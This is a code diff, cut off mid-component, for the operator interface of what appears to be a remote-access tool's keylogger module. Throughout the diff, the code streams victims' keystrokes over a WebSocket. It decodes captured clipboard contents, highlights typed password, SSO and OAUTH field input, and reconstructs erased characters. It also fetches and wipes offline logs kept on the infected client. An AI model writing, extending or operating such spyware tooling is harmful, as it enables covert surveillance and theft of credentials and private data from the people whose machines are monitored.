@@ -4,7 +4,7 @@ use dioxus::prelude::*;
 use futures_util::StreamExt;
 use shared::models::keylogger::KeyloggerAction;
 use std::time::Duration;
-use lucide_dioxus::{Keyboard, Trash2, Download, Play, Square};
+use lucide_dioxus::{Keyboard, Trash2, Download, Play, Square, AppWindow, RadioReceiver, Database, CircleCheck, Activity, Clipboard, Lock};
 
 #[derive(serde::Deserialize)]
 struct ResultItem {
@@ -15,6 +15,300 @@ struct ResultItem {
 #[derive(serde::Deserialize)]
 struct ResultsResponse {
     results: Vec<ResultItem>,
+}
+
+#[derive(Clone, PartialEq, Debug)]
+pub enum TextToken {
+    Normal(String),
+    Erased(String),
+}
+
+#[derive(Clone, PartialEq, Debug)]
+enum BlockType {
+    Window(String),
+    Sensitive(String, String), // (window_title, field_type)
+    Clipboard,
+    Unknown,
+}
+
+fn process_smart_text(raw_text: &str) -> Vec<TextToken> {
+    let mut tokens = Vec::new();
+    // Simulate backspaces properly using a buffer
+    // raw_text is a mix of normal characters and special tokens like [BACKSPACE], [TAB], etc.
+    let mut parts: Vec<&str> = raw_text.split("[BACKSPACE]").collect();
+    
+    // Fast path: no backspaces
+    if parts.len() == 1 {
+        if !raw_text.is_empty() {
+            tokens.push(TextToken::Normal(raw_text.to_string()));
+        }
+        return tokens;
+    }
+    
+    let mut current_normal = String::new();
+    let mut current_erased = String::new();
+    
+    // First part
+    current_normal.push_str(parts[0]);
+    
+    for part in parts.into_iter().skip(1) {
+        // A backspace occurred before this part.
+        // Pop the last char of current_normal.
+        if let Some(c) = current_normal.pop() {
+            // Keep track of what was erased. We insert at the start of the erased string
+            // because multiple backspaces erase backwards.
+            // Example: "ab" -> backspace -> "a" (erased "b") -> backspace -> "" (erased "ab")
+            current_erased.insert(0, c);
+        } else if !tokens.is_empty() {
+             // If current_normal is empty, we need to pop from the PREVIOUS Normal token.
+             // But to keep it simple and visual, let's just push what we have so far
+             // and start fresh, or just ignore backspaces on empty buffer.
+             // Actually, a simpler robust way for the UI:
+             // Let's just process it char by char for better control over the final array
+        }
+        
+        // After processing the backspace, we need to push the erased tokens if we are about to add normal text
+        if !part.is_empty() {
+             if !current_normal.is_empty() {
+                 tokens.push(TextToken::Normal(current_normal.clone()));
+                 current_normal.clear();
+             }
+             if !current_erased.is_empty() {
+                 tokens.push(TextToken::Erased(current_erased.clone()));
+                 current_erased.clear();
+             }
+             current_normal.push_str(part);
+        }
+    }
+    
+    if !current_normal.is_empty() {
+        tokens.push(TextToken::Normal(current_normal));
+    }
+    if !current_erased.is_empty() {
+        tokens.push(TextToken::Erased(current_erased));
+    }
+    
+    tokens
+}
+
+// A more robust character-level processor for backspaces
+fn process_smart_text_char(raw_text: &str) -> Vec<TextToken> {
+    let mut buffer: Vec<TextToken> = Vec::new();
+    let mut i = 0;
+    let chars: Vec<char> = raw_text.chars().collect();
+    
+    while i < chars.len() {
+        // Check if we are at a "[BACKSPACE]" tag
+        if chars[i] == '[' && i + 10 < chars.len() 
+            && chars[i+1] == 'B' && chars[i+2] == 'A' && chars[i+3] == 'C' && chars[i+4] == 'K' 
+            && chars[i+5] == 'S' && chars[i+6] == 'P' && chars[i+7] == 'A' && chars[i+8] == 'C' 
+            && chars[i+9] == 'E' && chars[i+10] == ']' 
+        {
+            let mut popped_char = None;
+            let mut should_remove_last = false;
+            
+            if let Some(TextToken::Normal(ref mut text)) = buffer.last_mut() {
+                if let Some(c) = text.pop() {
+                    popped_char = Some(c);
+                }
+                should_remove_last = text.is_empty();
+            }
+            
+            if let Some(c) = popped_char {
+                buffer.push(TextToken::Erased(c.to_string()));
+                if should_remove_last {
+                    let len = buffer.len();
+                    if len >= 2 { // Buffer has the newly pushed Erased token and the empty Normal token at len-2
+                        buffer.remove(len - 2);
+                    }
+                }
+            } else {
+                // Handle consecutive backspaces
+                if buffer.last().map(|t| matches!(t, TextToken::Erased(_))).unwrap_or(false) {
+                    // Find previous normal token to borrow from
+                    let mut char_to_prepend = None;
+                    let mut idx_to_remove = None;
+                    
+                    for j in (0..buffer.len()-1).rev() {
+                        if let TextToken::Normal(ref mut n_text) = buffer[j] {
+                            if let Some(c) = n_text.pop() {
+                                char_to_prepend = Some(c);
+                            }
+                            if n_text.is_empty() {
+                                idx_to_remove = Some(j);
+                            }
+                            break;
+                        }
+                    }
+                    
+                    if let Some(c) = char_to_prepend {
+                        if let Some(TextToken::Erased(ref mut text)) = buffer.last_mut() {
+                            text.insert(0, c);
+                        }
+                    }
+                    
+                    if let Some(idx) = idx_to_remove {
+                        buffer.remove(idx);
+                    }
+                }
+            }
+            
+            i += 11;
+        } else {
+            // It's a normal char or other special key
+            // Try to find if it's another special key like [TAB], [ESC], or [DEL]
+            let mut is_special = false;
+            if chars[i] == '[' {
+                let mut end_idx = None;
+                for j in i..chars.len() {
+                    if chars[j] == ']' {
+                        end_idx = Some(j);
+                        break;
+                    }
+                }
+                
+                if let Some(ej) = end_idx {
+                    let tag: String = chars[i..=ej].iter().collect();
+                    if tag == "[TAB]" || tag == "[ESC]" || tag == "[DEL]" {
+                        buffer.push(TextToken::Normal(tag));
+                        i = ej + 1;
+                        is_special = true;
+                    }
+                }
+            }
+            
+            if !is_special {
+                let c = chars[i];
+                if let Some(TextToken::Normal(ref mut text)) = buffer.last_mut() {
+                    text.push(c);
+                } else {
+                    buffer.push(TextToken::Normal(c.to_string()));
+                }
+                i += 1;
+            }
+        }
+    }
+    
+    // Merge consecutive erased tokens and normal tokens for cleaner DOM
+    let mut merged = Vec::new();
+    for token in buffer {
+        match token {
+            TextToken::Normal(t) => {
+                if let Some(TextToken::Normal(ref mut last)) = merged.last_mut() {
+                    last.push_str(&t);
+                } else {
+                    merged.push(TextToken::Normal(t));
+                }
+            }
+            TextToken::Erased(t) => {
+                 if let Some(TextToken::Erased(ref mut last)) = merged.last_mut() {
+                    last.push_str(&t);
+                } else {
+                    merged.push(TextToken::Erased(t));
+                }
+            }
+        }
+    }
+    
+    merged
+}
+
+fn parse_keystrokes(raw: &str) -> Vec<(BlockType, Vec<TextToken>)> {
+    let mut blocks = Vec::new();
+    if raw.is_empty() {
+        return blocks;
+    }
+    
+    // Split by our main tag markers
+    let mut current_pos = 0;
+    while current_pos < raw.len() {
+        let win_start = raw[current_pos..].find("\n\n[Active Window: ");
+        let clip_start = raw[current_pos..].find("\n\n[Clipboard Base64: ");
+        
+        // Find the next closest tag
+        let mut next_tag_idx = raw.len();
+        let mut is_win_tag = false;
+        
+        if let Some(w_idx) = win_start {
+            next_tag_idx = current_pos + w_idx;
+            is_win_tag = true;
+        }
+        if let Some(c_idx) = clip_start {
+            if current_pos + c_idx < next_tag_idx {
+                next_tag_idx = current_pos + c_idx;
+                is_win_tag = false;
+            }
+        }
+
+        // Add any untagged text before the tag
+        if next_tag_idx > current_pos {
+            let text = &raw[current_pos..next_tag_idx];
+            if !text.trim().is_empty() || blocks.is_empty() { // Keep initial untagged block if any
+                blocks.push((BlockType::Unknown, process_smart_text_char(text.trim_start())));
+            }
+        }
+
+        if next_tag_idx == raw.len() { break; }
+
+        current_pos = next_tag_idx;
+
+        if is_win_tag {
+            let tag_start = current_pos + "\n\n[Active Window: ".len();
+            if let Some(end_idx) = raw[tag_start..].find("]\n") {
+                let full_title = raw[tag_start..tag_start + end_idx].to_string();
+                
+                let b_type = if let Some(bracket_idx) = full_title.rfind(" [") {
+                    if full_title.ends_with(" FIELD]") {
+                        let field_type = &full_title[bracket_idx + 2..full_title.len() - 7];
+                        let clean_title = full_title[..bracket_idx].trim().to_string();
+                        BlockType::Sensitive(clean_title, field_type.to_string())
+                    } else {
+                        BlockType::Window(full_title)
+                    }
+                } else {
+                    BlockType::Window(full_title)
+                };
+                
+                let content_start = tag_start + end_idx + 2;
+                // Find next tag to determine content length
+                let next_win = raw[content_start..].find("\n\n[Active Window: ");
+                let next_clip = raw[content_start..].find("\n\n[Clipboard Base64: ");
+                
+                let next_block_dist = match (next_win, next_clip) {
+                    (Some(w), Some(c)) => w.min(c),
+                    (Some(w), None) => w,
+                    (None, Some(c)) => c,
+                    (None, None) => raw.len() - content_start,
+                };
+                
+                let content = raw[content_start..content_start + next_block_dist].to_string();
+                blocks.push((b_type, process_smart_text_char(&content)));
+                current_pos = content_start + next_block_dist;
+            } else {
+                current_pos += 1; // Parse error, move forward to prevent infinite loop
+            }
+        } else {
+            // Clipboard tag
+            let tag_start = current_pos + "\n\n[Clipboard Base64: ".len();
+            if let Some(end_idx) = raw[tag_start..].find("]\n") {
+                let content_b64 = raw[tag_start..tag_start + end_idx].to_string();
+                let decoded = {
+                    use base64::{Engine as _, engine::general_purpose};
+                    if let Ok(bytes) = general_purpose::STANDARD.decode(&content_b64) {
+                        String::from_utf8_lossy(&bytes).to_string()
+                    } else {
+                        "Failed to decode clipboard data".to_string()
+                    }
+                };
+                blocks.push((BlockType::Clipboard, vec![TextToken::Normal(decoded)]));
+                current_pos = tag_start + end_idx + 2;
+            } else {
+                current_pos += 1;
+            }
+        }
+    }
+    
+    blocks
 }
 
 #[component]
@@ -39,25 +333,25 @@ pub fn Keylogger(hwid: String) -> Element {
     let mut ws_connected = use_signal(|| false);
     let ws_reconnect_trigger = use_signal(|| 0);
     
-    // Auto-scroll the text area using a little javascript
     let _ = dioxus::prelude::document::eval(
         r#"
         if (window.__klScrollInterval) clearInterval(window.__klScrollInterval);
         window.__klScrollInterval = setInterval(() => {
-            const ta = document.getElementById('keylogger-live-textarea');
-            if (ta && ta.dataset.autoscroll === 'true') {
-                ta.scrollTop = ta.scrollHeight;
-            }
-        }, 100);
+            const containers = document.querySelectorAll('[data-autoscroll="true"]');
+            containers.forEach(c => {
+                if(c.scrollHeight - c.scrollTop - c.clientHeight < 150) {
+                    c.scrollTop = c.scrollHeight;
+                }
+            });
+        }, 200);
         "#
     );
 
     let ws_hwid_effect = hwid.clone();
     let ws_auth_effect = auth.clone();
 
-    // WebSocket for Live Streaming
     use_effect(move || {
-        ws_reconnect_trigger(); // Dependency tracking
+        ws_reconnect_trigger();
         if !is_live_streaming() {
             let _ = dioxus::prelude::document::eval("if (window.__klCleanup) window.__klCleanup();");
             ws_connected.set(false);
@@ -71,40 +365,15 @@ pub fn Keylogger(hwid: String) -> Element {
 
         let js_code = format!(
             r#"
-            console.log("[Keylogger] Connecting to WS:", "{hwid_url}");
-            
             let ws;
-            try {{
-                ws = new WebSocket("{hwid_url}");
-            }} catch (e) {{
-                console.error("[Keylogger] WS creation failed:", e);
-                dioxus.send(JSON.stringify({{ type: "error", message: e.message || "Failed to create socket" }}));
-                return;
-            }}
+            try {{ ws = new WebSocket("{hwid_url}"); }} catch (e) {{ return; }}
             
-            ws.onopen = () => {{
-                console.log("[Keylogger] WS connected");
-                dioxus.send(JSON.stringify({{ type: "connected" }}));
-            }};
+            ws.onopen = () => dioxus.send(JSON.stringify({{ type: "connected" }}));
+            ws.onmessage = (event) => dioxus.send(JSON.stringify({{ type: "message", text: event.data }}));
+            ws.onclose = () => dioxus.send(JSON.stringify({{ type: "disconnected" }}));
+            ws.onerror = () => dioxus.send(JSON.stringify({{ type: "error" }}));
             
-            ws.onmessage = (event) => {{
-                dioxus.send(JSON.stringify({{ type: "message", text: event.data }}));
-            }};
-            
-            ws.onclose = (event) => {{
-                console.log("[Keylogger] WS closed");
-                dioxus.send(JSON.stringify({{ type: "disconnected" }}));
-            }};
-            
-            ws.onerror = (err) => {{
-                console.error("[Keylogger] WS error:", err);
-                dioxus.send(JSON.stringify({{ type: "error" }}));
-            }};
-            
-            window.__klCleanup = () => {{
-                if (ws) ws.close();
-                window.__klCleanup = null;
-            }};
+            window.__klCleanup = () => {{ if (ws) ws.close(); window.__klCleanup = null; }};
             "#
         );
 
@@ -114,11 +383,11 @@ pub fn Keylogger(hwid: String) -> Element {
             while let Ok(msg_val) = ev.recv::<serde_json::Value>().await {
                 if let Some(msg_str) = msg_val.as_str() {
                     if let Ok(parsed) = serde_json::from_str::<serde_json::Value>(msg_str) {
-                        if let Some(msg_type) = parsed.get("type") {
-                            match msg_type.as_str() {
-                                Some("connected") => ws_connected.set(true),
-                                Some("disconnected") | Some("error") => ws_connected.set(false),
-                                Some("message") => {
+                        if let Some(msg_type) = parsed.get("type").and_then(|t| t.as_str()) {
+                            match msg_type {
+                                "connected" => ws_connected.set(true),
+                                "disconnected" | "error" => ws_connected.set(false),
+                                "message" => {
                                     if let Some(text) = parsed.get("text").and_then(|t| t.as_str()) {
                                         keystrokes_stream.with_mut(|s| s.push_str(text));
                                     }
@@ -136,10 +405,7 @@ pub fn Keylogger(hwid: String) -> Element {
         let _ = dioxus::prelude::document::eval(
             r#"
             if (window.__klCleanup) window.__klCleanup();
-            if (window.__klScrollInterval) {
-                clearInterval(window.__klScrollInterval);
-                window.__klScrollInterval = null;
-            }
+            if (window.__klScrollInterval) { clearInterval(window.__klScrollInterval); window.__klScrollInterval = null; }
             "#
         );
     });
@@ -172,9 +438,9 @@ pub fn Keylogger(hwid: String) -> Element {
         spawn(async move {
             let mut found = false;
             if let Some(client) = auth.api_client() {
-                for _ in 0..10 {
+                for _ in 0..15 {
                     tokio::time::sleep(Duration::from_secs(2)).await;
-                    if let Ok(resp) = client.get(format!("{}/api/clients/{}/results?plugin_id=8", api_url, hwid_clone)).send().await {
+                    if let Ok(resp) = client.get(format!("{}/api/clients/{}/results?plugin_id=16", api_url, hwid_clone)).send().await {
                         if let Ok(results) = resp.json::<ResultsResponse>().await {
                             if let Some(res) = results.results.first() {
                                 if res.status == "success" {
@@ -194,161 +460,281 @@ pub fn Keylogger(hwid: String) -> Element {
                 }
             }
             if !found {
-                fetched_offline_logs.set("Timed out waiting for offline logs. The client may be sleeping (high jitter). Please try fetching again later.".to_string());
+                fetched_offline_logs.set("Timed out waiting for offline logs. The client may be sleeping. Please try fetching again later.".to_string());
             }
             is_fetching_logs.set(false);
         });
     };
 
-
     rsx! {
         div {
-            class: "h-full flex flex-col font-['Inter'] text-[var(--text-primary)] bg-transparent",
+            class: "h-full flex flex-col font-['Inter'] text-[var(--text-primary)] bg-[#050505]",
             
-            // Toolbar
+            // Minimalistic Header
             div {
-                class: "flex items-center justify-between px-3 py-2 bg-[var(--surface-glass)] border-b border-[var(--border-subtle)]",
+                class: "flex items-center justify-between px-6 py-4 bg-transparent border-b border-[rgba(255,255,255,0.05)]",
                 
-                // Left Side (Icon + Name)
                 div {
-                    class: "flex items-center gap-2",
-                    Keyboard { size: 13, style: "color: var(--accent);" }
-                    span {
-                        class: "text-xs font-medium text-[var(--text-primary)]",
-                        "{display_name}"
+                    class: "flex items-center gap-3",
+                    div {
+                        class: "w-8 h-8 rounded-lg bg-[rgba(255,255,255,0.03)] flex items-center justify-center border border-[rgba(255,255,255,0.05)]",
+                        Keyboard { size: 16, class: "text-[var(--text-secondary)]" }
                     }
-                    
-                    div { class: "w-px h-4 bg-[var(--border-subtle)] mx-1" }
-                    
-                    span {
-                        class: "text-[10px] flex items-center gap-1.5",
-                        div {
-                            class: if ws_connected() {
-                                "w-1.5 h-1.5 rounded-full bg-[var(--severity-low)]"
-                            } else {
-                                "w-1.5 h-1.5 rounded-full bg-[var(--text-secondary)]"
+                    div {
+                        class: "flex flex-col",
+                        span { class: "text-sm font-medium tracking-wide", "{display_name}" }
+                        span {
+                            class: "text-[10px] text-[var(--text-secondary)] flex items-center gap-1.5",
+                            div {
+                                class: format!("w-1.5 h-1.5 rounded-full {}", if ws_connected() { "bg-emerald-500 shadow-[0_0_8px_rgba(16,185,129,0.5)]" } else { "bg-[var(--text-secondary)]" })
                             }
+                            if ws_connected() { "Streaming Active" } else { "Disconnected" }
                         }
-                        if ws_connected() { "Live" } else { "Offline" }
                     }
                 }
                 
-                // Right Side (Controls)
+                // Smart Controls
                 div {
-                    class: "flex items-center gap-2",
+                    class: "flex items-center gap-2 bg-[rgba(255,255,255,0.02)] p-1 rounded-lg border border-[rgba(255,255,255,0.05)]",
                     
-                    // Live Stream Button
                     button {
-                        class: "flex items-center gap-1.5 px-3 py-1 rounded text-[10px] font-medium transition-colors border-none outline-none cursor-pointer",
+                        class: "flex items-center gap-2 px-4 py-1.5 rounded-md text-[11px] font-medium transition-all duration-200 border-none outline-none cursor-pointer",
                         style: if is_live_streaming() {
-                            "background: rgba(255, 51, 51, 0.15); color: var(--severity-high);"
+                            "background: rgba(239, 68, 68, 0.1); color: #ef4444;"
                         } else {
-                            "background: var(--accent-dim); color: var(--accent);"
+                            "background: transparent; color: var(--text-secondary);"
                         },
                         onclick: move |_| {
                             let new_state = !is_live_streaming();
                             is_live_streaming.set(new_state);
-                            if new_state {
-                                action_sender.send(KeyloggerAction::Start);
-                            } else {
-                                action_sender.send(KeyloggerAction::Stop);
-                            }
+                            if new_state { action_sender.send(KeyloggerAction::Start); } else { action_sender.send(KeyloggerAction::Stop); }
                         },
-                        if is_live_streaming() {
-                            Square { size: 12 }
-                            "Stop Live"
-                        } else {
-                            Play { size: 12 }
-                            "Start Live"
-                        }
+                        if is_live_streaming() { Square { size: 13 } } else { RadioReceiver { size: 13 } }
+                        if is_live_streaming() { "Stop Intercept" } else { "Live Intercept" }
                     }
 
-                    div { class: "w-px h-4 bg-[var(--border-subtle)] mx-1" }
+                    div { class: "w-px h-4 bg-[rgba(255,255,255,0.1)] mx-1" }
                     
-                    // Offline Recording Toggle
                     button {
-                        class: "flex items-center gap-1.5 px-3 py-1 rounded text-[10px] font-medium transition-colors border-none outline-none cursor-pointer",
+                        class: "flex items-center gap-2 px-4 py-1.5 rounded-md text-[11px] font-medium transition-all duration-200 border-none outline-none cursor-pointer",
                         style: if is_offline_recording() {
-                            "background: rgba(255, 51, 51, 0.15); color: var(--severity-high);"
+                            "background: rgba(16, 185, 129, 0.1); color: #10b981;"
                         } else {
-                            "background: var(--surface-hover); color: var(--text-primary);"
+                            "background: transparent; color: var(--text-secondary);"
                         },
                         onclick: move |_| {
                             let new_state = !is_offline_recording();
                             is_offline_recording.set(new_state);
-                            if new_state {
-                                action_sender.send(KeyloggerAction::StartOffline);
-                            } else {
-                                action_sender.send(KeyloggerAction::StopOffline);
-                            }
+                            if new_state { action_sender.send(KeyloggerAction::StartOffline); } else { action_sender.send(KeyloggerAction::StopOffline); }
                         },
-                        if is_offline_recording() {
-                            Square { size: 12 }
-                            "Stop Offline Recording"
-                        } else {
-                            Play { size: 12 }
-                            "Start Offline Recording"
-                        }
+                        if is_offline_recording() { CircleCheck { size: 13 } } else { Database { size: 13 } }
+                        if is_offline_recording() { "Recording Active" } else { "Local Log" }
                     }
 
-                    // Fetch Offline Logs
+                    div { class: "w-px h-4 bg-[rgba(255,255,255,0.1)] mx-1" }
+
                     button {
-                        class: "flex items-center gap-1.5 px-3 py-1 rounded text-[10px] font-medium transition-colors border-none outline-none cursor-pointer bg-[var(--surface-hover)] text-[var(--text-primary)] hover:bg-[var(--surface-hover-subtle)]",
+                        class: "flex items-center justify-center w-7 h-7 rounded-md transition-colors bg-transparent border-none outline-none cursor-pointer text-[var(--text-secondary)] hover:bg-[rgba(255,255,255,0.05)] hover:text-[var(--text-primary)] disabled:opacity-50",
                         disabled: is_fetching_logs(),
+                        title: "Fetch Local Logs",
                         onclick: fetch_logs,
-                        Download { size: 12 }
-                        if is_fetching_logs() { "Fetching..." } else { "Fetch Offline Logs" }
+                        Download { size: 14 }
                     }
 
-                    // Clear Actions
                     button {
-                        class: "flex items-center justify-center w-6 h-6 rounded transition-colors bg-transparent border-none outline-none cursor-pointer text-[var(--text-secondary)] hover:bg-[rgba(239,68,68,0.1)] hover:text-[var(--severity-high)]",
-                        title: "Clear Live Viewer & Remote Logs",
+                        class: "flex items-center justify-center w-7 h-7 rounded-md transition-colors bg-transparent border-none outline-none cursor-pointer text-[var(--text-secondary)] hover:bg-[rgba(239,68,68,0.1)] hover:text-red-400",
+                        title: "Wipe all logs",
                         onclick: move |_| {
                             keystrokes_stream.set(String::new());
                             action_sender.send(KeyloggerAction::ClearOfflineLogs);
                             fetched_offline_logs.set(String::new());
                         },
-                        Trash2 { size: 12 }
+                        Trash2 { size: 14 }
                     }
                 }
             }
 
-            // Main Content Split
+            // Main Log View
             div {
-                class: "flex-1 flex gap-4 p-4 bg-[#0a0a0f] overflow-hidden",
+                class: "flex-1 flex overflow-hidden",
                 
-                // Live Stream Area
+                // Live Stream Blocks
                 div {
-                    class: "flex-1 flex flex-col",
-                    span { class: "text-xs font-medium text-[var(--text-secondary)] mb-2", "Live Stream" }
-                    textarea {
-                        id: "keylogger-live-textarea",
-                        class: "flex-1 resize-none bg-[#111118] text-[var(--text-primary)] font-mono text-sm p-4 rounded-xl border border-[var(--border-subtle)] outline-none focus:border-[var(--accent)] transition-colors",
-                        readonly: true,
+                    class: "flex-1 flex flex-col border-r border-[rgba(255,255,255,0.03)] overflow-hidden",
+                    div {
+                        class: "flex-1 overflow-y-auto p-6 space-y-6",
                         "data-autoscroll": "true",
-                        value: "{keystrokes_stream}",
-                        placeholder: "Waiting for keystrokes..."
+                        
+                        if keystrokes_stream().is_empty() {
+                            div {
+                                class: "h-full flex flex-col items-center justify-center text-[var(--text-secondary)] opacity-50 space-y-3",
+                                Activity { size: 32, class: "animate-pulse" }
+                                span { class: "text-xs font-medium tracking-wider", "WAITING FOR INPUT..." }
+                            }
+                        } else {
+                            for (block_type, content) in parse_keystrokes(&keystrokes_stream()) {
+                                match block_type {
+                                    BlockType::Clipboard => rsx! {
+                                        div {
+                                            class: "flex flex-col gap-2 group",
+                                            div {
+                                                class: "inline-flex items-center gap-2 px-2.5 py-1 rounded-md bg-[rgba(59,130,246,0.1)] border border-[rgba(59,130,246,0.2)] w-fit backdrop-blur-sm",
+                                                Clipboard { size: 11, class: "text-blue-400 opacity-90" }
+                                                span { class: "text-[11px] font-bold text-blue-400 transition-colors", "CLIPBOARD COPIED" }
+                                            }
+                                            div {
+                                                class: "text-[13px] text-blue-300 whitespace-pre-wrap pl-3 ml-1.5 border-l-2 border-blue-500/30 font-mono leading-relaxed opacity-90 bg-blue-500/5 p-2 rounded-r-md",
+                                                for token in content {
+                                                    match token {
+                                                        TextToken::Normal(t) => rsx!{ span { "{t}" } },
+                                                        TextToken::Erased(t) => rsx!{ span { class: "line-through text-red-500/80 mx-0.5", "{t}" } }
+                                                    }
+                                                }
+                                            }
+                                        }
+                                    },
+                                    BlockType::Sensitive(window, field_type) => rsx! {
+                                        div {
+                                            class: "flex flex-col gap-2 group",
+                                            div {
+                                                class: format!("inline-flex items-center gap-2 px-2.5 py-1 rounded-md border w-fit backdrop-blur-sm {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "bg-[rgba(99,102,241,0.1)] border-[rgba(99,102,241,0.2)]" } else { "bg-[rgba(16,185,129,0.1)] border-[rgba(16,185,129,0.2)]" }),
+                                                Lock { size: 11, class: format!("opacity-90 {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-400" } else { "text-emerald-400" }) }
+                                                span { class: format!("text-[11px] font-bold transition-colors {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-400" } else { "text-emerald-400" }), "{window} - {field_type} FIELD" }
+                                            }
+                                            div {
+                                                class: format!("text-[13px] whitespace-pre-wrap pl-3 ml-1.5 border-l-2 font-mono leading-relaxed opacity-100 font-bold {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-300 border-indigo-500/30" } else { "text-emerald-300 border-emerald-500/30" }),
+                                                for token in content {
+                                                    match token {
+                                                        TextToken::Normal(t) => rsx!{ span { "{t}" } },
+                                                        TextToken::Erased(t) => rsx!{ span { class: "line-through text-red-500/80 mx-0.5", "{t}" } }
+                                                    }
+                                                }
+                                            }
+                                        }
+                                    },
+                                    BlockType::Window(window) => rsx! {
+                                        div {
+                                            class: "flex flex-col gap-2 group",
+                                            div {
+                                                class: "inline-flex items-center gap-2 px-2.5 py-1 rounded-md bg-[rgba(255,255,255,0.03)] border border-[rgba(255,255,255,0.05)] w-fit backdrop-blur-sm",
+                                                AppWindow { size: 11, class: "text-[var(--text-secondary)] opacity-80" }
+                                                span { class: "text-[11px] font-medium text-[var(--text-secondary)] group-hover:text-[var(--text-primary)] transition-colors", "{window}" }
+                                            }
+                                            div {
+                                                class: "text-[13px] text-[var(--text-primary)] whitespace-pre-wrap pl-3 ml-1.5 border-l-2 border-[rgba(255,255,255,0.05)] font-mono leading-relaxed opacity-90",
+                                                for token in content {
+                                                    match token {
+                                                        TextToken::Normal(t) => rsx!{ span { "{t}" } },
+                                                        TextToken::Erased(t) => rsx!{ span { class: "line-through text-red-500/80 mx-0.5 font-bold", "{t}" } }
+                                                    }
+                                                }
+                                            }
+                                        }
+                                    },
+                                    BlockType::Unknown => rsx! {
+                                        div {
+                                            class: "text-[13px] text-[var(--text-primary)] whitespace-pre-wrap pl-3 ml-1.5 font-mono leading-relaxed opacity-70",
+                                            for token in content {
+                                                match token {
+                                                    TextToken::Normal(t) => rsx!{ span { "{t}" } },
+                                                    TextToken::Erased(t) => rsx!{ span { class: "line-through text-red-500/80 mx-0.5 font-bold", "{t}" } }
+                                                }
+                                            }
+                                        }
+                                    }
+                                }
+                            }
+                        }
                     }
                 }
 
-                // Offline Logs Area
+                // Offline Logs View (Split Panel)
                 if !fetched_offline_logs().is_empty() {
                     div {
-                        class: "flex-1 flex flex-col",
+                        class: "flex-1 flex flex-col max-w-[50%] bg-[rgba(255,255,255,0.01)]",
                         div {
-                            class: "flex justify-between items-center mb-2",
-                            span { class: "text-xs font-medium text-[var(--text-secondary)]", "Fetched Offline Logs" }
+                            class: "flex justify-between items-center px-6 py-3 border-b border-[rgba(255,255,255,0.03)] bg-[rgba(255,255,255,0.02)]",
+                            span { class: "text-xs font-semibold tracking-wider text-[var(--text-secondary)]", "LOCAL ARCHIVE" }
                             button {
-                                class: "text-[10px] text-[var(--text-secondary)] hover:text-[var(--text-primary)] bg-transparent border-none cursor-pointer transition-colors",
+                                class: "text-[10px] text-[var(--text-secondary)] hover:text-white bg-[rgba(255,255,255,0.05)] px-2 py-1 rounded border-none cursor-pointer transition-colors",
                                 onclick: move |_| fetched_offline_logs.set(String::new()),
-                                "Close Viewer"
+                                "CLOSE"
                             }
                         }
-                        textarea {
-                            class: "flex-1 resize-none bg-[#111118] text-[#fbbf24] font-mono text-sm p-4 rounded-xl border border-[var(--border-subtle)] outline-none",
-                            readonly: true,
-                            value: "{fetched_offline_logs}"
+                        div {
+                            class: "flex-1 overflow-y-auto p-6 space-y-6",
+                            for (block_type, content) in parse_keystrokes(&fetched_offline_logs()) {
+                                match block_type {
+                                    BlockType::Clipboard => rsx! {
+                                        div {
+                                            class: "flex flex-col gap-2",
+                                            div {
+                                                class: "inline-flex items-center gap-2 px-2.5 py-1 rounded-md bg-[rgba(59,130,246,0.1)] border border-[rgba(59,130,246,0.2)] w-fit",
+                                                Clipboard { size: 11, class: "text-blue-400 opacity-80" }
+                                                span { class: "text-[11px] font-bold text-blue-400 opacity-90", "CLIPBOARD COPIED" }
+                                            }
+                                            div {
+                                                class: "text-[13px] text-blue-300 whitespace-pre-wrap pl-3 ml-1.5 border-l-2 border-blue-500/30 font-mono leading-relaxed opacity-90 bg-blue-500/5 p-2 rounded-r-md",
+                                                for token in content {
+                                                    match token {
+                                                        TextToken::Normal(t) => rsx!{ span { "{t}" } },
+                                                        TextToken::Erased(t) => rsx!{ span { class: "line-through text-red-500/70 mx-0.5", "{t}" } }
+                                                    }
+                                                }
+                                            }
+                                        }
+                                    },
+                                    BlockType::Sensitive(window, field_type) => rsx! {
+                                        div {
+                                            class: "flex flex-col gap-2",
+                                            div {
+                                                class: format!("inline-flex items-center gap-2 px-2.5 py-1 rounded-md border w-fit {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "bg-[rgba(99,102,241,0.1)] border-[rgba(99,102,241,0.2)]" } else { "bg-[rgba(16,185,129,0.1)] border-[rgba(16,185,129,0.2)]" }),
+                                                Lock { size: 11, class: format!("opacity-80 {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-400" } else { "text-emerald-400" }) }
+                                                span { class: format!("text-[11px] font-bold opacity-90 {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-400" } else { "text-emerald-400" }), "{window} - {field_type} FIELD" }
+                                            }
+                                            div {
+                                                class: format!("text-[13px] whitespace-pre-wrap pl-3 ml-1.5 border-l-2 font-mono leading-relaxed opacity-100 font-bold {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-300 border-[rgba(99,102,241,0.3)]" } else { "text-emerald-300 border-[rgba(16,185,129,0.3)]" }),
+                                                for token in content {
+                                                    match token {
+                                                        TextToken::Normal(t) => rsx!{ span { "{t}" } },
+                                                        TextToken::Erased(t) => rsx!{ span { class: "line-through text-red-500/70 mx-0.5", "{t}" } }
+                                                    }
+                                                }
+                                            }
+                                        }
+                                    },
+                                    BlockType::Window(window) => rsx! {
+                                        div {
+                                            class: "flex flex-col gap-2",
+                                            div {
+                                                class: "inline-flex items-center gap-2 px-2.5 py-1 rounded-md bg-[rgba(255,191,36,0.05)] border border-[rgba(255,191,36,0.1)] w-fit",
+                                                Database { size: 11, class: "text-[#fbbf24] opacity-80" }
+                                                span { class: "text-[11px] font-medium text-[#fbbf24] opacity-90", "{window}" }
+                                            }
+                                            div {
+                                                class: "text-[13px] text-[#fbbf24] whitespace-pre-wrap pl-3 ml-1.5 border-l-2 border-[rgba(255,191,36,0.1)] font-mono leading-relaxed opacity-80",
+                                                for token in content {
+                                                    match token {
+                                                        TextToken::Normal(t) => rsx!{ span { "{t}" } },
+                                                        TextToken::Erased(t) => rsx!{ span { class: "line-through text-red-500/70 mx-0.5", "{t}" } }
+                                                    }
+                                                }
+                                            }
+                                        }
+                                    },
